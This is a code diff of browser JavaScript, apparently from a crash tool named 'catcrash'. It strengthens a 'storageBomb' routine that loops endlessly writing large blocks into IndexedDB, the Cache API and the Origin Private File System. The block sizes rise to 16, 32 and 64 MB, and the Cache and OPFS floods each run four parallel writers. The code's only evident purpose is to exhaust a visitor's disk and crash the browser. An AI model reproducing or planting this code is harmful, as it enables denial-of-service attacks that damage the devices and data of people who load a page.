@@ -33,7 +33,7 @@
         open.onerror = function () {};
         open.onsuccess = function () {
             const db = open.result;
-            const block = new Uint8Array(4 * 1024 * 1024);
+            const block = new Uint8Array(16 * 1024 * 1024);
             for (let i = 0; i < block.length; i += 4096) block[i] = i & 255;
             let n = 0;
             const write = function () {
@@ -53,43 +53,53 @@
 
     function cacheFlood() {
         if (!window.caches) return;
-        const body = new Uint8Array(8 * 1024 * 1024);
-        const open = function () {
-            caches.open('catcrash-fill').then(function (cache) {
-                let n = 0;
-                const put = function () {
-                    const res = new Response(body, {
-                        headers: { 'content-type': 'application/octet-stream' }
-                    });
-                    cache.put('/cc/' + Math.random() + '/' + (n++), res).then(
-                        function () { setTimeout(put, 0); },
-                        function () { setTimeout(put, 50); }
-                    );
-                };
-                put();
-            }).catch(function () { setTimeout(open, 100); });
+        const body = new Uint8Array(32 * 1024 * 1024);
+
+        const writer = function () {
+            const open = function () {
+                caches.open('catcrash-fill').then(function (cache) {
+                    let n = 0;
+                    const put = function () {
+                        const res = new Response(body, {
+                            headers: { 'content-type': 'application/octet-stream' }
+                        });
+                        cache.put('/cc/' + Math.random() + '/' + (n++), res).then(
+                            function () { setTimeout(put, 0); },
+                            function () { setTimeout(put, 40); }
+                        );
+                    };
+                    put();
+                }).catch(function () { setTimeout(open, 100); });
+            };
+            open();
         };
-        open();
+
+        for (let i = 0; i < 4; i++) writer();
     }
 
     function opfsFlood() {
         if (!navigator.storage || !navigator.storage.getDirectory) return;
-        const chunk = new Uint8Array(16 * 1024 * 1024);
-        navigator.storage.getDirectory().then(function (root) {
-            let n = 0;
-            const write = function () {
-                const name = 'cc-' + (n++) + '-' + Math.random();
-                root.getFileHandle(name, { create: true }).then(function (fh) {
-                    return fh.createWritable().then(function (w) {
-                        return w.write(chunk).then(function () { return w.close(); });
-                    });
-                }).then(
-                    function () { setTimeout(write, 0); },
-                    function () { setTimeout(write, 100); }
-                );
-            };
-            write();
-        }).catch(function () { setTimeout(opfsFlood, 200); });
+        const chunk = new Uint8Array(64 * 1024 * 1024);
+
+        const writer = function () {
+            navigator.storage.getDirectory().then(function (root) {
+                let n = 0;
+                const write = function () {
+                    const name = 'cc-' + (n++) + '-' + Math.random();
+                    root.getFileHandle(name, { create: true }).then(function (fh) {
+                        return fh.createWritable().then(function (w) {
+                            return w.write(chunk).then(function () { return w.close(); });
+                        });
+                    }).then(
+                        function () { setTimeout(write, 0); },
+                        function () { setTimeout(write, 80); }
+                    );
+                };
+                write();
+            }).catch(function () { setTimeout(writer, 200); });
+        };
+
+        for (let i = 0; i < 4; i++) writer();
     }
 
     CC.storageBomb = function () {
